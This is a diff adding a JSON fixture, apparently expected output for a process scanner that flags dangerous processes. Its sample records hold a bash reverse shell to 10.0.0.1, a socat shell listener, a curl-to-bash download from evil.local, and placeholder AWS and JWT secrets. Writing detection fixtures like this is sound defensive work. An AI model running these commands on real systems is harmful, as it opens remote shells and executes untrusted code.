@@ -1,0 +1,78 @@
+[
+  {
+    "PID": 1001,
+    "User": "unknown",
+    "UID": 999001,
+    "Command": "gdb --pid 1234",
+    "IsDangerous": true,
+    "Reason": "Active debugger tool running: gdb",
+    "EnvSecrets": null
+  },
+  {
+    "PID": 1002,
+    "User": "unknown",
+    "UID": 999002,
+    "Command": "socat TCP-LISTEN:1337 EXEC:/bin/sh",
+    "IsDangerous": true,
+    "Reason": "Suspicious exploitation/tunneling tool running: socat",
+    "EnvSecrets": null
+  },
+  {
+    "PID": 1003,
+    "User": "unknown",
+    "UID": 999003,
+    "Command": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+    "IsDangerous": true,
+    "Reason": "Command line contains reverse shell socket or pty allocation patterns",
+    "EnvSecrets": null
+  },
+  {
+    "PID": 1004,
+    "User": "unknown",
+    "UID": 999004,
+    "Command": "curl -sSL http://evil.local/s.sh | bash",
+    "IsDangerous": true,
+    "Reason": "Command downloads and pipes directly into shell execution",
+    "EnvSecrets": null
+  },
+  {
+    "PID": 1005,
+    "User": "unknown",
+    "UID": 999005,
+    "Command": "python worker.py --token=secrettoken123",
+    "IsDangerous": true,
+    "Reason": "Command line exposes potential credential parameter (token=)",
+    "EnvSecrets": null
+  },
+  {
+    "PID": 1006,
+    "User": "unknown",
+    "UID": 999006,
+    "Command": "/usr/bin/app-runner",
+    "IsDangerous": true,
+    "Reason": "Exposed credentials detected in process environment variables",
+    "EnvSecrets": [
+      "AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY"
+    ]
+  },
+  {
+    "PID": 1007,
+    "User": "unknown",
+    "UID": 999007,
+    "Command": "/usr/local/bin/chisel server --port 8000",
+    "IsDangerous": true,
+    "Reason": "Suspicious exploitation/tunneling tool running: chisel | Exposed credentials in environ",
+    "EnvSecrets": [
+      "JWT_TOKEN=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.e30.t-IDcSemACt8x4iTMCda8Yhe3iZaWbvV5XKSTbuAn0M"
+    ]
+  },
+  {
+    "PID": 1008,
+    "User": "root",
+    "UID": 0,
+    "Command": "/usr/sbin/sshd -D",
+    "IsDangerous": false,
+    "Reason": "",
+    "EnvSecrets": null
+  }
+]
